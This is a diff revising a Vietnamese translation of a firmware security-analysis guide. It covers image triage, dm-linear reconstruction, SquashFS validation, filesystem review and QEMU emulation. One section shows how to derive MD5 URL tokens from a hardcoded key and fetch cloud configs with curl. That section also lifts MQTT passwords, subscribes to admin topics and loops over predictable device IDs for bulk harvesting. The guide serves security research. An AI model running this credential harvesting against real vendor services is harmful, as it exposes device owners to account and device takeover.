+#### <span class="translation-source-anchor" id="triage-the-complete-media-image"></span>Phân loại nhanh toàn bộ ảnh đĩa
 
-Trước tiên, hãy xác minh rằng quá trình thu thập đã hoàn tất, kích thước ổn định và không còn tiến trình ghi nào đang giữ ảnh đĩa. Nếu tên tệp mã hóa địa chỉ bắt đầu/kết thúc, hãy so sánh phạm vi đó với số byte thực tế. Khôi phục GPT ở chế độ chỉ đọc và chỉ gắn phạm vi cần thiết; **không** chạy `vgchange -ay` trên một physical volume không đáng tin cậy trên máy trạm, vì có thể xảy ra xung đột volume group và ghi ngoài ý muốn.<sup>[[9]](#references)</sup>
+Trước tiên, hãy xác minh quá trình thu thập đã hoàn tất, kích thước đã ổn định và không còn tiến trình ghi nào đang giữ ảnh đĩa. Nếu tên tệp mã hóa địa chỉ bắt đầu/kết thúc, hãy so sánh phạm vi đó với số byte thực tế. Khôi phục GPT ở chế độ chỉ đọc và chỉ gắn phạm vi cần thiết; **đừng** chạy `vgchange -ay` trên một volume vật lý không đáng tin cậy tại máy trạm vì có thể xảy ra xung đột nhóm volume và ghi dữ liệu ngoài ý muốn.<sup>[[9]](#references)</sup>
 
 ```bash
 stat -c '%s bytes' firmware.bin
@@ -237,20 +237,20 @@ sudo losetup --find --show --read-only \
   --offset "$PART_OFF" --sizelimit "$PART_LEN" firmware.bin
 ```
 
-Ưu tiên dùng VM dùng một lần khi logic init ban đầu hoặc một ngăn xếp LVM cần xử lý toàn bộ image. Nhật ký khởi động cũ từ phân vùng boot tiêu chuẩn đặc biệt hữu ích: bootloader có thể đã ghi lại offset của proprietary container, độ dài thành phần, lựa chọn slot, quy tắc căn chỉnh và quá trình xác minh chữ ký. Dùng các giá trị đó để tách command line/kernel/initramfs được nhúng, sau đó xác thực riêng từng đầu ra bằng `file`, magic bytes và `binwalk`; đọc đến cuối container có thể vô tình nối thêm initrd, đối tượng ACPI hoặc chữ ký vào kernel.<sup>[[9]](#references)</sup>
+Ưu tiên dùng máy ảo có thể loại bỏ sau khi sử dụng nếu logic khởi động ban đầu hoặc ngăn xếp LVM cần truy cập toàn bộ ảnh đĩa. Nhật ký khởi động cũ từ phân vùng khởi động tiêu chuẩn đặc biệt hữu ích: bộ nạp khởi động có thể đã ghi lại độ lệch của vùng chứa độc quyền, độ dài thành phần, lựa chọn khe, quy tắc căn chỉnh và quá trình xác minh chữ ký. Dùng các giá trị đó để trích xuất dòng lệnh/kernel/initramfs nhúng, rồi xác thực riêng từng đầu ra bằng `file`, byte ma thuật và `binwalk`; đọc đến cuối vùng chứa có thể vô tình nối thêm initrd, đối tượng ACPI, hoặc chữ ký vào kernel.<sup>[[9]](#references)</sup>
 
-#### Khôi phục sơ đồ ánh xạ block lúc khởi động
+#### <span class="translation-source-anchor" id="recover-the-boot-time-block-map"></span>Khôi phục ánh xạ khối tại thời điểm khởi động
 
-Trích xuất initramfs của kernel và reverse `/init` cùng mọi thư viện lưu trữ. Trong [Reversing Tools & Basic Methods](../../reversing/reversing-tools-basic-methods/), lần theo các tham chiếu chuỗi cho `/proc/cmdline`, `/dev/mapper/`, `dmsetup`, `BLKGETSIZE64` và đường dẫn phân vùng; sau đó truy vết đoạn code chọn slot A/B đang hoạt động và tạo bảng. Các điểm bắt đầu hữu ích trong radare2 là `r2 -A init`, `afl`, `pdf @ main` và `pdf @ fcn.xxxxx`.<sup>[[9]](#references)</sup>
+Giải nén initramfs của kernel và phân tích ngược `/init` cùng mọi thư viện lưu trữ. Trong [Công cụ đảo ngược & phương pháp cơ bản](../../reversing/reversing-tools-basic-methods/), hãy lần theo các tham chiếu chuỗi cho `/proc/cmdline`, `/dev/mapper/`, `dmsetup`, `BLKGETSIZE64` và các đường dẫn phân vùng; sau đó lần theo mã chọn khe A/B đang hoạt động và tạo bảng. Các điểm bắt đầu hữu ích trong radare2 là `r2 -A init`, `afl`, `pdf @ main` và `pdf @ fcn.xxxxx`.<sup>[[9]](#references)</sup>
 
-linear target ánh xạ các dải liên tiếp của một thiết bị ảo sang các dải trên một hoặc nhiều thiết bị nền. Bảng hai phân đoạn được khôi phục thường có dạng sau (mọi vị trí và độ dài đều tính theo sector 512 byte):<sup>[[9]](#references)[[10]](#references)</sup>
+Target linear ánh xạ các dải liên tiếp của một thiết bị ảo sang các dải trên một hoặc nhiều thiết bị nền. Bảng hai phân đoạn được khôi phục thường có dạng sau (mọi vị trí và độ dài đều tính theo sector 512 byte):<sup>[[9]](#references)[[10]](#references)</sup>
 
 ```text
 0              <seg1_sectors> linear /dev/mmcblk0p2 0
 <seg1_sectors> <seg2_sectors> linear /dev/mmcblk0p4 <tail_start>
 ```
 
-Tái tạo chính xác phép tính số học của mã máy, bao gồm độ rộng số nguyên, phép dịch bit và chuyển đổi đơn vị. Ví dụ, biểu thức sau làm tròn kích thước byte xuống ranh giới 4-KiB rồi mới chuyển đổi sang sector 512-byte; thay bằng `p4_bytes // 512` sẽ làm dịch phần cuối được chọn đi `p4_bytes % 4096` khi phân vùng không căn chỉnh theo trang.<sup>[[9]](#references)</sup>
+Hãy tái tạo chính xác phép tính số học của mã máy, bao gồm độ rộng số nguyên, phép dịch bit và chuyển đổi đơn vị. Ví dụ, biểu thức sau làm tròn xuống kích thước byte đến ranh giới 4 KiB rồi mới chuyển đổi sang sector 512 byte; thay bằng `p4_bytes // 512` sẽ dịch phần cuối được chọn đi `p4_bytes % 4096` mỗi khi phân vùng không căn chỉnh theo trang.<sup>[[9]](#references)</sup>
 
 ```python
 p4_sectors = (p4_bytes >> 12) << 3
@@ -258,11 +258,11 @@ effective_bytes = p4_sectors * 512
 tail_start = effective_bytes - tail_distance
 ```
 
-Tái tạo một ảnh phân tích phẳng bằng cách sao chép các vùng theo thứ tự trong bảng, dùng các khối có kích thước giới hạn thay vì tải toàn bộ bản dump phương tiện vào bộ nhớ. Cách này cũng tránh tạo các thiết bị mapper phía host. Giữ riêng các xác nhận về offset suy ra từ GPT, số sector đảo ngược và độ dài đầu ra thu được.<sup>[[9]](#references)</sup>
+Tái tạo một ảnh phân tích phẳng bằng cách sao chép các dải theo thứ tự trong bảng với các khối có giới hạn, thay vì nạp toàn bộ bản dump phương tiện vào bộ nhớ. Cách này cũng tránh tạo các thiết bị mapper trên máy chủ. Hãy giữ các độ lệch lấy từ GPT, số sector đảo ngược và độ dài đầu ra kết quả thành các điều kiện kiểm tra riêng.<sup>[[9]](#references)</sup>
 
-#### Phân biệt lỗi hỏng dữ liệu với lỗi tái tạo cố định
+#### <span class="translation-source-anchor" id="distinguish-corruption-from-a-constant-reconstruction-error"></span>Phân biệt hỏng dữ liệu với lỗi tái dựng có độ lệch cố định
 
-Với SquashFS, hãy kiểm tra magic `hsqs` và giải mã trường `bytes_used` 64-bit little-endian tại offset 40 của superblock trước khi chạy `unsquashfs`. Nếu quá trình giải nén thất bại ở một số cấu trúc không liên quan, hãy tìm kiếm trong một vùng rộng quanh các vị trí dự kiến và yêu cầu các ứng viên có cấu trúc vững chắc: một khối metadata giải nén được, nhiều mục thư mục hợp lệ liên tiếp, các trường inode hợp lý, một root inode nhất quán với số lượng inode hoặc cấu trúc metadata toàn vẹn hợp lệ. Chỉ một kết quả khớp magic là chưa đủ.<sup>[[9]](#references)</sup>
+Với SquashFS, hãy kiểm tra magic `hsqs` và giải mã trường `bytes_used` 64 bit theo little-endian tại độ lệch 40 của superblock trước khi chạy `unsquashfs`. Nếu quá trình giải nén thất bại ở nhiều cấu trúc không liên quan, hãy tìm kiếm trong một vùng rộng quanh các vị trí dự kiến và yêu cầu các ứng viên có cấu trúc vững chắc: một khối siêu dữ liệu có thể giải nén, nhiều mục thư mục hợp lệ liên tiếp, các trường inode hợp lý, inode gốc nhất quán với số lượng inode hoặc cấu trúc siêu dữ liệu toàn vẹn hợp lệ. Một phép khớp ma thuật đơn lẻ là chưa đủ.<sup>[[9]](#references)</sup>
 
 ```python
 import struct
@@ -275,19 +275,19 @@ nominal_end = (bytes_used + 4095) & ~4095
 print(hex(bytes_used), hex(nominal_end))
 ```
 
-Khi cùng một signed delta khiến các cấu trúc độc lập trở nên hợp lệ—ví dụ metadata thư mục và một bản ghi verity—nguyên nhân có khả năng cao là lỗi tính toán vị trí bắt đầu segment có tính hệ thống, chứ không phải thiếu byte. Hãy quay lại phép tính ngược và tìm phần dư bị loại bỏ, signedness, tràn số hoặc cách làm tròn theo sector/page trước khi thử khôi phục dữ liệu mồ côi hoặc vá metadata của filesystem.<sup>[[9]](#references)</sup>
+Khi cùng một độ lệch có dấu khiến các cấu trúc độc lập trở nên hợp lệ—chẳng hạn như siêu dữ liệu thư mục và bản ghi verity—nguyên nhân có khả năng cao là lỗi có tính hệ thống ở điểm bắt đầu phân đoạn, chứ không phải thiếu byte. Hãy quay lại phép tính đảo ngược và tìm phần dư bị loại bỏ, vấn đề dấu, tràn số hoặc làm tròn theo sector/trang trước khi thử khôi phục dữ liệu mồ côi hay vá siêu dữ liệu hệ thống tệp.<sup>[[9]](#references)</sup>
 
-Cuối cùng, hãy phân biệt các ranh giới bảo vệ: các volume LUKS được TPM seal bảo vệ tính bảo mật dữ liệu, trong khi mapping dm-verity đã ký bảo vệ tính toàn vẹn của root filesystem. Software TPM không thể khôi phục khóa được seal với TPM vật lý ban đầu, và việc khởi động một SquashFS đã bị sửa đổi thông qua init chỉ dành cho nghiên cứu, vốn bỏ qua bước xác minh verity, không làm giả chữ ký hay phá vỡ dm-verity.<sup>[[9]](#references)</sup>
+Cuối cùng, hãy phân biệt rõ các ranh giới bảo vệ: các ổ LUKS được niêm phong bằng TPM bảo vệ tính bảo mật của dữ liệu, trong khi ánh xạ dm-verity có chữ ký bảo vệ tính toàn vẹn của hệ thống tệp gốc. TPM phần mềm không thể khôi phục khóa được niêm phong bằng TPM vật lý ban đầu; việc khởi động SquashFS đã chỉnh sửa thông qua một init chỉ dùng cho nghiên cứu và bỏ qua xác minh verity cũng không giả mạo chữ ký hay phá vỡ dm-verity.<sup>[[9]](#references)</sup>
 
-## Phân tích Firmware
+## <span class="translation-source-anchor" id="analyzing-firmware"></span>Phân tích firmware
 
-Sau khi có firmware, cần phân tích kỹ để hiểu cấu trúc và các lỗ hổng tiềm ẩn. Quá trình này sử dụng nhiều công cụ để phân tích và trích xuất dữ liệu có giá trị từ image firmware.
+Sau khi thu được firmware, việc phân tích kỹ lưỡng là thiết yếu để hiểu cấu trúc và các lỗ hổng tiềm ẩn của nó. Quá trình này bao gồm việc sử dụng nhiều công cụ để phân tích và trích xuất dữ liệu có giá trị từ ảnh firmware.
 
-### Công cụ phân tích ban đầu
+### <span class="translation-source-anchor" id="initial-analysis-tools"></span>Công cụ phân tích ban đầu
 
-Để xem thêm các công cụ và tài liệu đọc về phân tích firmware, hãy xem [phần firmware trong Third-Party Tools and Resources](../../generic-methodologies-and-resources/third-party-tools-and-resources.md#firmware).
+Để xem thêm các công cụ và tài liệu đọc về phân tích firmware, hãy xem [mục firmware trong Công cụ và Tài nguyên của Bên thứ ba](../../generic-methodologies-and-resources/third-party-tools-and-resources.md#firmware).
 
-Có một số lệnh để kiểm tra ban đầu tệp nhị phân (được gọi là `<bin>`). Các lệnh này giúp xác định loại tệp, trích xuất chuỗi, phân tích dữ liệu nhị phân, đồng thời tìm hiểu chi tiết về phân vùng và filesystem:
+Có sẵn một bộ lệnh để kiểm tra sơ bộ tệp nhị phân (được gọi là `<bin>`). Các lệnh này giúp xác định loại tệp, trích xuất chuỗi, phân tích dữ liệu nhị phân và tìm hiểu chi tiết về phân vùng cũng như hệ thống tệp:
 
 ```bash
 file <bin>
@@ -298,13 +298,13 @@ hexdump -C <bin> | head #useful for finding signatures in the header
 fdisk -lu <bin> #lists partitions and filesystems, if there are multiple
 ```
 
-Để đánh giá trạng thái mã hóa của image, hãy kiểm tra **entropy** bằng `binwalk -E <bin>`. Entropy thấp cho thấy có thể không có mã hóa, còn entropy cao cho thấy có thể có mã hóa hoặc nén.
+Để đánh giá trạng thái mã hóa của ảnh, hãy kiểm tra **entropy** bằng `binwalk -E <bin>`. Entropy thấp cho thấy dữ liệu có thể không được mã hóa, còn entropy cao cho thấy khả năng dữ liệu đã được mã hóa hoặc nén.
 
-Để trích xuất **các tệp nhúng**, bạn nên tham khảo tài liệu **file-data-carving-recovery-tools** và dùng **binvis.io** để kiểm tra tệp.
+Để trích xuất **tệp nhúng**, nên dùng các công cụ và tài nguyên như tài liệu **file-data-carving-recovery-tools** và **binvis.io** để kiểm tra tệp.
 
-### Trích xuất hệ thống tệp
+### <span class="translation-source-anchor" id="extracting-the-filesystem"></span>Trích xuất hệ thống tệp
 
-Thông thường, có thể trích xuất hệ thống tệp bằng `binwalk -ev <bin>`. Các tệp thường được giải nén vào một thư mục có tên theo loại hệ thống tệp (ví dụ: squashfs, ubifs). Tuy nhiên, khi **binwalk** không nhận diện được loại hệ thống tệp do thiếu magic bytes, cần trích xuất thủ công. Cách làm là dùng `binwalk` để xác định offset của hệ thống tệp, sau đó dùng lệnh `dd` để tách hệ thống tệp:
+Thông thường, có thể dùng `binwalk -ev <bin>` để trích xuất hệ thống tệp, thường vào một thư mục được đặt tên theo loại hệ thống tệp (ví dụ: squashfs, ubifs). Tuy nhiên, khi **binwalk** không nhận diện được loại hệ thống tệp do thiếu các byte ma thuật, cần phải trích xuất thủ công. Việc này bao gồm dùng `binwalk` để xác định độ lệch của hệ thống tệp, sau đó dùng lệnh `dd` để trích xuất riêng phần hệ thống tệp:
 
 ```bash
 $ binwalk DIR850L_REVB.bin
@@ -312,53 +312,53 @@ $ binwalk DIR850L_REVB.bin
 $ dd if=DIR850L_REVB.bin bs=1 skip=1704084 of=dir.squashfs
 ```
 
-Sau đó, tùy thuộc vào loại filesystem (ví dụ: squashfs, cpio, jffs2, ubifs), sẽ dùng các lệnh khác nhau để trích xuất thủ công nội dung.
+Sau đó, tùy theo loại hệ thống tệp (ví dụ: squashfs, cpio, jffs2, ubifs), sẽ dùng các lệnh khác nhau để trích xuất thủ công nội dung.
 
-### Phân tích filesystem
+### <span class="translation-source-anchor" id="filesystem-analysis"></span>Phân tích hệ thống tệp
 
-Sau khi trích xuất filesystem, quá trình tìm kiếm lỗi bảo mật bắt đầu. Cần chú ý đến các network daemon không an toàn, thông tin xác thực hardcoded, API endpoint, chức năng của máy chủ cập nhật, mã chưa biên dịch, script khởi động và binary đã biên dịch để phân tích offline.
+Sau khi trích xuất hệ thống tệp, quá trình tìm kiếm lỗ hổng bảo mật bắt đầu. Cần chú ý đến các dịch vụ mạng nền không an toàn, thông tin xác thực được mã hóa cứng, điểm cuối API, chức năng máy chủ cập nhật, mã chưa biên dịch, tập lệnh khởi động và các tệp nhị phân đã biên dịch để phân tích ngoại tuyến.
 
-**Các vị trí** và **mục quan trọng** cần kiểm tra bao gồm:
+Các **vị trí chính** và **mục** cần kiểm tra gồm:
 
 - **etc/shadow** và **etc/passwd** để tìm thông tin xác thực người dùng
-- Chứng chỉ SSL và khóa trong **etc/ssl**
-- Tệp cấu hình và script có thể chứa lỗ hổng
-- Binary nhúng để phân tích thêm
-- Các web server và binary thường gặp trên thiết bị IoT
+- Chứng chỉ và khóa SSL trong **etc/ssl**
+- Tệp cấu hình và tập lệnh có thể chứa lỗ hổng
+- Các tệp nhị phân nhúng để phân tích thêm
+- Máy chủ web và tệp nhị phân thường gặp trên thiết bị IoT
 
-Một số công cụ hỗ trợ phát hiện thông tin nhạy cảm và lỗ hổng trong filesystem:
+Một số công cụ hỗ trợ phát hiện thông tin nhạy cảm và lỗ hổng trong hệ thống tệp:
 
 - [**LinPEAS**](https://github.com/carlospolop/PEASS-ng) và [**Firmwalker**](https://github.com/craigz28/firmwalker) để tìm kiếm thông tin nhạy cảm
-- [**The Firmware Analysis and Comparison Tool (FACT)**](https://github.com/fkie-cad/FACT_core) để phân tích firmware toàn diện
-- [**FwAnalyzer**](https://github.com/cruise-automation/fwanalyzer), [**ByteSweep**](https://gitlab.com/bytesweep/bytesweep), [**ByteSweep-go**](https://gitlab.com/bytesweep/bytesweep-go) và [**EMBA**](https://github.com/e-m-b-a/emba) để phân tích tĩnh và động
+- [**Công cụ Phân tích và So sánh Firmware (FACT)**](https://github.com/fkie-cad/FACT_core) để phân tích firmware toàn diện
+- [**FwAnalyzer**](https://github.com/cruise-automation/fwanalyzer), [**ByteSweep**](https://gitlab.com/bytesweep/bytesweep), [**ByteSweep-go**](https://gitlab.com/bytesweep/bytesweep-go), và [**EMBA**](https://github.com/e-m-b-a/emba) để phân tích tĩnh và động
 
-### Kiểm tra bảo mật trên binary đã biên dịch
+### <span class="translation-source-anchor" id="security-checks-on-compiled-binaries"></span>Kiểm tra bảo mật trên tệp nhị phân đã biên dịch
 
-Cần kiểm tra kỹ cả mã nguồn lẫn binary đã biên dịch được tìm thấy trong filesystem để phát hiện lỗ hổng. Các công cụ như **checksec.sh** cho binary Unix và **PESecurity** cho binary Windows giúp xác định những binary không được bảo vệ và có thể bị khai thác.
+Cần rà soát cả mã nguồn lẫn các tệp nhị phân đã biên dịch trong hệ thống tệp để tìm lỗ hổng. Các công cụ như **checksec.sh** dành cho tệp nhị phân Unix và **PESecurity** dành cho tệp nhị phân Windows giúp xác định những tệp nhị phân thiếu biện pháp bảo vệ và có thể bị khai thác.
 
-## Thu thập cấu hình cloud và thông tin xác thực MQTT qua token URL được suy ra
+## <span class="translation-source-anchor" id="harvesting-cloud-config-and-mqtt-credentials-via-derived-url-tokens"></span>Thu thập cấu hình đám mây và thông tin xác thực MQTT qua token URL được tạo suy ra
 
-Nhiều hub IoT lấy cấu hình riêng cho từng thiết bị từ một cloud endpoint có dạng:<sup>[[5]](#references)</sup>
+Nhiều hub IoT lấy cấu hình riêng cho từng thiết bị từ một điểm cuối đám mây có dạng:<sup>[[5]](#references)</sup>
 
 - `https://<api-host>/pf/<deviceId>/<token>`
 
-Trong quá trình phân tích firmware, bạn có thể phát hiện `<token>` được suy ra cục bộ từ device ID bằng một secret hardcoded, chẳng hạn:
+Trong quá trình phân tích firmware, bạn có thể phát hiện `<token>` được tạo cục bộ từ ID thiết bị bằng một khóa bí mật được mã hóa cứng, chẳng hạn như:
 
-- token = MD5( deviceId || STATIC_KEY ) và được biểu diễn dưới dạng hex viết hoa
+- token = MD5( deviceId || STATIC_KEY ) và được biểu diễn dưới dạng hệ thập lục phân viết hoa
 
-Thiết kế này cho phép bất kỳ ai biết deviceId và STATIC_KEY tạo lại URL rồi tải cấu hình cloud, thường làm lộ thông tin xác thực MQTT dạng plaintext và tiền tố topic.
+Thiết kế này cho phép bất kỳ ai biết deviceId và STATIC_KEY tái tạo URL và lấy cấu hình đám mây, thường làm lộ thông tin xác thực MQTT dạng văn bản thuần và tiền tố chủ đề.
 
 Quy trình thực tế:
 
-1) Trích xuất deviceId từ log khởi động UART
+1) Trích xuất deviceId từ nhật ký khởi động UART
 
-- Kết nối bộ chuyển đổi UART 3.3V (TX/RX/GND) và ghi lại log:
+- Kết nối bộ chuyển đổi UART 3,3 V (TX/RX/GND) và ghi lại nhật ký:
 
 ```bash
 picocom -b 115200 /dev/ttyUSB0
 ```
 
-- Tìm các dòng in ra mẫu URL cấu hình cloud và địa chỉ broker, ví dụ:
+- Tìm các dòng hiển thị mẫu URL cấu hình đám mây và địa chỉ broker, chẳng hạn như:
 
 ```
 Online Config URL https://api.vendor.tld/pf/<deviceId>/<token>
@@ -367,9 +367,9 @@ MQTT: mqtt://mq-gw.vendor.tld:8001
 
 2) Khôi phục STATIC_KEY và thuật toán token từ firmware
 
-- Nạp các binary vào Ghidra/radare2 và tìm đường dẫn cấu hình ("/pf/") hoặc cách sử dụng MD5.
+- Nạp các tệp nhị phân vào Ghidra/radare2 và tìm đường dẫn cấu hình ("/pf/") hoặc cách sử dụng MD5.
 - Xác nhận thuật toán (ví dụ: MD5(deviceId||STATIC_KEY)).
-- Tạo token bằng Bash và chuyển digest thành chữ hoa:
+- Tạo token bằng Bash và chuyển digest sang chữ hoa:
 
 ```bash
 DEVICE_ID="d88b00112233"
@@ -379,7 +379,7 @@ printf "%s" "${DEVICE_ID}${STATIC_KEY}" | md5sum | awk '{print toupper($1)}'
 
 3) Thu thập cấu hình đám mây và thông tin xác thực MQTT
 
-- Tạo URL rồi tải JSON bằng curl; phân tích bằng jq để trích xuất secrets:
+- Tạo URL rồi lấy JSON bằng curl; phân tích bằng jq để trích xuất các bí mật:
 
 ```bash
 API_HOST="https://api.vendor.tld"
@@ -388,9 +388,9 @@ curl -sS "$API_HOST/pf/${DEVICE_ID}/${TOKEN}" | jq .
 # Fields often include: mqtt host/port, clientId, username, password, topic prefix (tpkfix)
 ```
 
-4) Lạm dụng MQTT plaintext và ACL topic yếu (nếu có)
+4) Lạm dụng MQTT dạng văn bản thuần và ACL chủ đề yếu (nếu có)
 
-- Dùng thông tin xác thực đã khôi phục để subscribe các topic bảo trì và tìm các sự kiện nhạy cảm:
+- Dùng thông tin xác thực đã khôi phục để đăng ký nhận các chủ đề bảo trì và tìm kiếm sự kiện nhạy cảm:
 
 ```bash
 mosquitto_sub -h <broker> -p <port> -V mqttv311 \
@@ -398,10 +398,10 @@ mosquitto_sub -h <broker> -p <port> -V mqttv311 \
   -t "<topic_prefix>/<deviceId>/admin" -v
 ```
 
-5) Liệt kê các device ID có thể dự đoán (ở quy mô lớn, khi được ủy quyền)
+5) Liệt kê các ID thiết bị có thể dự đoán (ở quy mô lớn, khi được cấp phép)
 
-- Nhiều hệ sinh thái nhúng các byte OUI/loại sản phẩm/loại thiết bị của nhà cung cấp, theo sau là hậu tố tuần tự.
-- Bạn có thể lặp qua các ID ứng viên, tạo token và tự động truy xuất cấu hình bằng chương trình:
+- Nhiều hệ sinh thái nhúng các byte OUI/nhà cung cấp, sản phẩm và loại thiết bị, theo sau là hậu tố tuần tự.
+- Bạn có thể lần lượt thử các ID ứng viên, tạo token và truy xuất cấu hình bằng chương trình:
 
 ```bash
 API_HOST="https://api.vendor.tld"; STATIC_KEY="cf50deadbeef"; PREFIX="d88b1603" # OUI+type
@@ -413,60 +413,60 @@ done
 ```
 
 Ghi chú
-- Luôn có được sự cho phép rõ ràng trước khi thực hiện enumeration hàng loạt.
-- Khi có thể, hãy ưu tiên emulation hoặc static analysis để khôi phục secrets mà không sửa đổi hardware mục tiêu.
+- Luôn xin cấp phép rõ ràng trước khi thử liệt kê hàng loạt.
+- Khi có thể, hãy ưu tiên mô phỏng hoặc phân tích tĩnh để khôi phục bí mật mà không sửa đổi phần cứng mục tiêu.
 
 
-Quá trình emulation firmware cho phép thực hiện **dynamic analysis** hoạt động của thiết bị hoặc một chương trình riêng lẻ. Cách tiếp cận này có thể gặp khó khăn do phụ thuộc vào hardware hoặc kiến trúc, nhưng việc chuyển root filesystem hoặc các binary cụ thể sang thiết bị có cùng kiến trúc và endianness, chẳng hạn như Raspberry Pi, hoặc sang máy ảo dựng sẵn, có thể hỗ trợ thực hiện thêm các bài kiểm thử.
+Quá trình mô phỏng firmware cho phép **phân tích động** hoạt động của thiết bị hoặc một chương trình riêng lẻ. Cách tiếp cận này có thể gặp trở ngại do phụ thuộc vào phần cứng hoặc kiến trúc, nhưng việc chuyển hệ thống tệp gốc hoặc các tệp nhị phân cụ thể sang thiết bị có kiến trúc và thứ tự byte phù hợp, chẳng hạn như Raspberry Pi, hoặc sang máy ảo dựng sẵn, có thể hỗ trợ việc kiểm thử thêm.
 
-### Emulation các Binary Riêng lẻ
+### <span class="translation-source-anchor" id="emulating-individual-binaries"></span>Mô phỏng từng tệp nhị phân riêng lẻ
 
-Để kiểm tra từng chương trình riêng lẻ, điều quan trọng là phải xác định endianness và kiến trúc CPU của chương trình đó.
+Khi kiểm tra các chương trình đơn lẻ, điều quan trọng là phải xác định thứ tự byte và kiến trúc CPU của chương trình.
 
-#### Ví dụ với Kiến trúc MIPS
+#### <span class="translation-source-anchor" id="example-with-mips-architecture"></span>Ví dụ với kiến trúc MIPS
 
-Để emulation một binary có kiến trúc MIPS, có thể dùng lệnh:
+Để mô phỏng một tệp nhị phân cho kiến trúc MIPS, có thể dùng lệnh:
 
 ```bash
 file ./squashfs-root/bin/busybox
 ```
 
-Và để cài đặt các công cụ giả lập cần thiết:
+Và để cài đặt các công cụ mô phỏng cần thiết:
 
 ```bash
 sudo apt-get install qemu qemu-user qemu-user-static qemu-system-arm qemu-system-mips qemu-system-x86 qemu-utils
 ```
 
-Với MIPS (big-endian), dùng `qemu-mips`; với các binary little-endian, có thể dùng `qemu-mipsel`.
+Với MIPS (big-endian), dùng `qemu-mips`; còn với các tệp nhị phân little-endian, hãy chọn `qemu-mipsel`.
 
-#### Mô phỏng kiến trúc ARM
+#### <span class="translation-source-anchor" id="arm-architecture-emulation"></span>Mô phỏng kiến trúc ARM
 
-Với các binary ARM, quy trình tương tự, sử dụng emulator `qemu-arm` để mô phỏng.
+Với các tệp nhị phân ARM, quy trình tương tự; trình mô phỏng `qemu-arm` được dùng để mô phỏng.
 
-### Mô phỏng toàn hệ thống
+### <span class="translation-source-anchor" id="full-system-emulation"></span>Mô phỏng toàn bộ hệ thống
 
-Các công cụ như [Firmadyne](https://github.com/firmadyne/firmadyne), [Firmware Analysis Toolkit](https://github.com/attify/firmware-analysis-toolkit) và các công cụ khác hỗ trợ mô phỏng toàn bộ firmware, tự động hóa quy trình và hỗ trợ phân tích động.
+Các công cụ như [Firmadyne](https://github.com/firmadyne/firmadyne), [Bộ công cụ phân tích firmware](https://github.com/attify/firmware-analysis-toolkit) và những công cụ khác hỗ trợ mô phỏng toàn bộ firmware, tự động hóa quy trình và hỗ trợ phân tích động.
 
-### Tái dựng root filesystem đã tách và xác minh để mô phỏng
+### <span class="translation-source-anchor" id="reconstructing-split-and-verified-root-filesystems-for-emulation"></span>Tái dựng hệ thống tệp gốc đã chia tách và được xác minh để mô phỏng
 
-Nếu superblock của SquashFS có thể đọc được nhưng các offset của inode, thư mục hoặc bảng fragment không hợp lý, đừng vội vá `unsquashfs`. Hãy reverse binary khởi động sớm và tái tạo đồ thị thiết bị block mà nó tạo ra: các hệ thống nhúng có thể cung cấp một phân vùng root danh nghĩa nhưng lại dựng filesystem thực bằng ánh xạ `dm-linear` nối thêm các sector lấy từ một phân vùng khác. Kiểm tra chỉ dựa trên superblock vẫn có thể thành công ngay cả khi mọi block metadata phía sau đều bị lệch.<sup>[[11]](#references)</sup>
+Nếu superblock SquashFS có thể đọc được nhưng các độ lệch của inode, thư mục hoặc bảng phân mảnh lại không hợp lý, đừng vội vá `unsquashfs`. Hãy dịch ngược tệp nhị phân khởi động sớm và tái tạo đồ thị thiết bị khối mà nó tạo ra: các hệ thống nhúng có thể hiển thị một phân vùng gốc danh nghĩa, nhưng lại tạo hệ thống tệp thực bằng ánh xạ `dm-linear` nối thêm các sector mượn từ một phân vùng khác. Các kiểm tra chỉ dựa trên superblock vẫn có thể thành công ngay cả khi mọi khối siêu dữ liệu tiếp theo đều bị dịch chuyển.<sup>[[11]](#references)</sup>
 
-Giữ nguyên chính xác các phép tính số học của firmware. Cụ thể, hãy xác định độ dài được tính bằng byte, sector 512 byte hay page 4 KiB; tái tạo các phép dịch bit và cắt cụt theo đúng thứ tự ban đầu; đồng thời tính đến các vùng đuôi phụ thuộc vào bank trong bố cục A/B. Ví dụ, `(partition_bytes >> 12) << 3` trước tiên cắt cụt đến ranh giới 4 KiB rồi mới biểu diễn kết quả theo sector 512 byte; thay bằng `partition_bytes // 512` có thể làm dịch extent được nối thêm vài kilobyte và làm hỏng mọi bảng SquashFS phía sau.<sup>[[11]](#references)</sup>
+Giữ nguyên chính xác phép tính số học của firmware. Đặc biệt, hãy xác định độ dài được tính bằng byte, sector 512 byte hay trang 4 KiB; tái hiện các phép dịch bit và cắt cụt theo đúng thứ tự ban đầu; đồng thời tính đến các vùng đuôi phụ thuộc vào bank trong bố cục A/B. Ví dụ, `(partition_bytes >> 12) << 3` trước tiên cắt cụt đến ranh giới 4 KiB rồi mới biểu diễn kết quả theo sector 512 byte; thay bằng `partition_bytes // 512` có thể khiến vùng nối thêm bị dịch chuyển vài kilobyte và làm hỏng toàn bộ các bảng SquashFS phía sau.<sup>[[11]](#references)</sup>
 
-Một quy trình xác thực hữu ích:<sup>[[11]](#references)</sup>
+Một quy trình xác thực hữu ích là:<sup>[[11]](#references)</sup>
 
-1. Khôi phục thiết bị nguồn, sector bắt đầu và độ dài của từng segment `dm-linear` từ binary verifier/init.
-2. Nối hoặc ánh xạ các extent mà không làm thay đổi quy tắc căn chỉnh.
-3. Nếu vẫn không trích xuất được, chỉ tìm kiếm trong một vùng nhỏ quanh ranh giới dự đoán và yêu cầu có nhiều cấu trúc metadata hợp lệ liên tiếp, thay vì chỉ chấp nhận một superblock có vẻ hợp lý.
-4. Chạy `unsquashfs` nguyên bản trên image đã tái dựng; duyệt thành công mọi thư mục và fragment là bằng chứng thuyết phục hơn `unsquashfs -stat`.
+1. Khôi phục thiết bị nguồn, sector bắt đầu và độ dài của từng đoạn `dm-linear` từ tệp nhị phân verifier/init.
+2. Nối hoặc ánh xạ các vùng mà không làm thay đổi quy tắc căn chỉnh.
+3. Nếu vẫn không trích xuất được, chỉ tìm trong một phạm vi nhỏ quanh ranh giới dự đoán và yêu cầu có nhiều cấu trúc siêu dữ liệu hợp lệ liên tiếp, thay vì chỉ chấp nhận một superblock có vẻ hợp lý.
+4. Chạy `unsquashfs` nguyên bản trên ảnh đã tái dựng; duyệt thành công toàn bộ thư mục và fragment là bằng chứng thuyết phục hơn `unsquashfs -stat`.
 
-#### Thay thế dm-verity do nhà phân tích kiểm soát
+#### <span class="translation-source-anchor" id="analyst-controlled-dm-verity-replacement"></span>Thay thế dm-verity do nhà phân tích kiểm soát
 
